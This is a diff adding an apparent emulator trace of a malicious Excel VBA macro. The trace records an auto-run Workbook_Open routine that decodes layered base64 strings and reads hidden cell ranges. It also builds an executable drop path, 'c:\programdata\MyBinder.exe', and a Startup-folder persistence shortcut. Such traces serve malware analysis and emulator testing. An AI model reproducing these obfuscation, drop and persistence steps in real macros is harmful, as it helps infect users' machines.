@@ -1,0 +1,181 @@
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/ThisWorkbook.cls:9::workbook_open , FullEvaluation    , workbook_open()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/ThisWorkbook.cls:18::workbook_open , FullEvaluation    , var10 = 10
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/ThisWorkbook.cls:20::workbook_open , PartialEvaluation , Sheet1.Activate()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:2::RoutineWork , FullEvaluation    , RoutineWork()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:4::RoutineWork , FullEvaluation    , naming = "MyBinder"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:6::RoutineWork , FullEvaluation    , resolves = "VVhwd1kxWXliSFZhUnprell6RjRUbUZYVG5saU0wNTJXbTVSZFZSclZsVllSVnA1V1ZjeGJHUXlPWGxoTVhneVRrTTBkMHhxVFhkTmVrVTE="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:144::DecodeBase64 , FullEvaluation    , DecodeBase64()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .DataType = "bin.base64"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .Text = "VVhwd1kxWXliSFZhUnprell6RjRUbUZYVG5saU0wNTJXbTVSZFZSclZsVllSVnA1V1ZjeGJHUXlPWGxoTVhneVRrTTBkMHhxVFhkTmVrVTE="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:148::DecodeBase64 , FullEvaluation    , b = "UXpwY1YybHVaRzkzYzF4TmFXTnliM052Wm5RdVRrVlVYRVp5WVcxbGQyOXlhMXgyTkM0d0xqTXdNekU1"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , FullEvaluation    , With Object(ADODB.Stream)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Open()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 1
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Write("UXpwY1YybHVaRzkzYzF4TmFXTnliM052Wm5RdVRrVlVYRVp5WVcxbGQyOXlhMXgyTkM0d0xqTXdNekU1")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Position = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 2
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Charset = "utf-8"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:151::DecodeBase64 , FullEvaluation    , DecodeBase64 = "UXpwY1YybHVaRzkzYzF4TmFXTnliM052Wm5RdVRrVlVYRVp5WVcxbGQyOXlhMXgyTkM0d0xqTXdNekU1"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:152::DecodeBase64 , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:8::RoutineWork , FullEvaluation    , resolves1 = "UXpwY1YybHVaRzkzYzF4TmFXTnliM052Wm5RdVRrVlVYRVp5WVcxbGQyOXlhMXgyTkM0d0xqTXdNekU1"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:144::DecodeBase64 , FullEvaluation    , DecodeBase64()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .DataType = "bin.base64"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .Text = "UXpwY1YybHVaRzkzYzF4TmFXTnliM052Wm5RdVRrVlVYRVp5WVcxbGQyOXlhMXgyTkM0d0xqTXdNekU1"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:148::DecodeBase64 , FullEvaluation    , b = "QzpcV2luZG93c1xNaWNyb3NvZnQuTkVUXEZyYW1ld29ya1x2NC4wLjMwMzE5"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , FullEvaluation    , With Object(ADODB.Stream)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Open()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 1
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Write("QzpcV2luZG93c1xNaWNyb3NvZnQuTkVUXEZyYW1ld29ya1x2NC4wLjMwMzE5")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Position = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 2
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Charset = "utf-8"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:151::DecodeBase64 , FullEvaluation    , DecodeBase64 = "QzpcV2luZG93c1xNaWNyb3NvZnQuTkVUXEZyYW1ld29ya1x2NC4wLjMwMzE5"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:152::DecodeBase64 , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:10::RoutineWork , FullEvaluation    , resolves2 = "QzpcV2luZG93c1xNaWNyb3NvZnQuTkVUXEZyYW1ld29ya1x2NC4wLjMwMzE5"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:144::DecodeBase64 , FullEvaluation    , DecodeBase64()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .DataType = "bin.base64"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .Text = "QzpcV2luZG93c1xNaWNyb3NvZnQuTkVUXEZyYW1ld29ya1x2NC4wLjMwMzE5"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:148::DecodeBase64 , FullEvaluation    , b = "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , FullEvaluation    , With Object(ADODB.Stream)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Open()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 1
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Write("C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Position = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 2
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Charset = "utf-8"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:151::DecodeBase64 , FullEvaluation    , DecodeBase64 = "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:152::DecodeBase64 , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:12::RoutineWork , FullEvaluation    , resolves3 = "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:14::RoutineWork , FullEvaluation    , shorts = "A124"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:16::RoutineWork , FullEvaluation    , excavator = "A183:A185"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:18::RoutineWork , FullEvaluation    , domso = "A100"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:19::RoutineWork , PartialEvaluation , Dir("C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319", vbDirectory)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:19::RoutineWork , PartialEvaluation , IF Dir(resolves3, vbDirectory) = "" -> Dir(resolves3, vbDirectory) = ""
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:140::UName , FullEvaluation    , UName()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:141::UName , EnvEmulation      , Environ("USERNAME") -> "Public"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:141::UName , FullEvaluation    , UName = "Public"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:29::RoutineWork , FullEvaluation    , rocketscience = "Public"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:33::RoutineWork , PartialEvaluation , Range(...)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:33::RoutineWork , UnresolvedValue   , host-data: Range(...) has no configured workbook value; using symbolic Range(...)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:33::RoutineWork , PartialEvaluation , var = Range(...).Value
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:41::RoutineWork , PartialEvaluation , Worksheets(...)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:41::RoutineWork , UnresolvedValue   , host-data: Sheets(...) has no configured workbook sheet; using symbolic Sheets(...)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:41::RoutineWork , PartialEvaluation , Worksheets(...).Range("A183:A185")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:41::RoutineWork , PartialEvaluation , Set rngList = Worksheets(...).Range("A183:A185")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:42::RoutineWork , FullEvaluation    , strList = ""
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:43::RoutineWork , PartialEvaluation , FOR Each cl in Worksheets(...).Range("A183:A185")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:46::RoutineWork , FullEvaluation    , strList = ""
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:65::RoutineWork , FullEvaluation    , baplu = "VEcxV05GcFJQVDA9"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:68::RoutineWork , FullEvaluation    , sion(0) = 46
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:69::RoutineWork , FullEvaluation    , sion(1) = 108
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:70::RoutineWork , FullEvaluation    , sion(2) = 110
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:71::RoutineWork , FullEvaluation    , sion(3) = 107
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:144::DecodeBase64 , FullEvaluation    , DecodeBase64()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .DataType = "bin.base64"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .Text = "VEcxV05GcFJQVDA9"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:148::DecodeBase64 , FullEvaluation    , b = "TG1WNFpRPT0="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , FullEvaluation    , With Object(ADODB.Stream)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Open()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 1
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Write("TG1WNFpRPT0=")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Position = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 2
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Charset = "utf-8"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:151::DecodeBase64 , FullEvaluation    , DecodeBase64 = "TG1WNFpRPT0="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:152::DecodeBase64 , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:74::RoutineWork , FullEvaluation    , dimms3 = "TG1WNFpRPT0="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:144::DecodeBase64 , FullEvaluation    , DecodeBase64()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .DataType = "bin.base64"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .Text = "TG1WNFpRPT0="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:148::DecodeBase64 , FullEvaluation    , b = "LmV4ZQ=="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , FullEvaluation    , With Object(ADODB.Stream)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Open()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 1
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Write("LmV4ZQ==")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Position = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 2
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Charset = "utf-8"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:151::DecodeBase64 , FullEvaluation    , DecodeBase64 = "LmV4ZQ=="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:152::DecodeBase64 , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:77::RoutineWork , FullEvaluation    , dimms4 = "LmV4ZQ=="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:144::DecodeBase64 , FullEvaluation    , DecodeBase64()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , EnvEmulation      , CreateObject("Microsoft.XMLDOM")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:146::DecodeBase64 , FullEvaluation    , With Object(Microsoft.XMLDOM.Element(b64))
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .DataType = "bin.base64"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:147::DecodeBase64 , FullEvaluation    , .Text = "LmV4ZQ=="
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:148::DecodeBase64 , FullEvaluation    , b = ".exe"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:148::DecodeBase64 , StringValue       , b -> ".exe"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , EnvEmulation      , CreateObject("ADODB.Stream")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:149::DecodeBase64 , FullEvaluation    , With Object(ADODB.Stream)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Open()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 1
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , HostAction        , Object(ADODB.Stream).Write(".exe")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Position = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Type = 2
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:150::DecodeBase64 , FullEvaluation    , .Charset = "utf-8"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:151::DecodeBase64 , FullEvaluation    , DecodeBase64 = ".exe"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:151::DecodeBase64 , StringValue       , DecodeBase64 -> ".exe"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:152::DecodeBase64 , FullEvaluation    , Object(ADODB.Stream).Close()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:80::RoutineWork , FullEvaluation    , dimms5 = ".exe"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:80::RoutineWork , StringValue       , dimms5 -> ".exe"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:84::RoutineWork , FullEvaluation    , pieces = ""
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:85::RoutineWork , FullEvaluation    , distros = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:87::RoutineWork , FullEvaluation    , daemon_name = "c:\\programdata\\MyBinder.exe"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:87::RoutineWork , StringValue       , daemon_name -> "c:\\programdata\\MyBinder.exe"
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:88::RoutineWork , PartialEvaluation , raymond_davis = "C:\\Users\\Public" & "\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\" + naming + StrConv(sion, vbUnicode)
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:105::distributor , FullEvaluation    , distributor()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:107::distributor , PartialEvaluation , Dir("c:\\programdata\\MyBinder.exe")
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:107::distributor , PartialEvaluation , IF Len(Dir(daemon_name)) = 0 -> Len(Dir(daemon_name)) = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:92::RoutineWork , FullEvaluation    , distros = 0
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:105::distributor , FullEvaluation    , distributor()
+VBA:4a87ee5ecd46a3fab735656b77d0e4fea8d3d72f3a6e0fb791999a2dfe8d59d2/Module1.bas:107::distributor , PartialEvaluation , Dir("C:\\Users\\Public" & "\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\" + naming + StrConv(sion, vbUnicode))
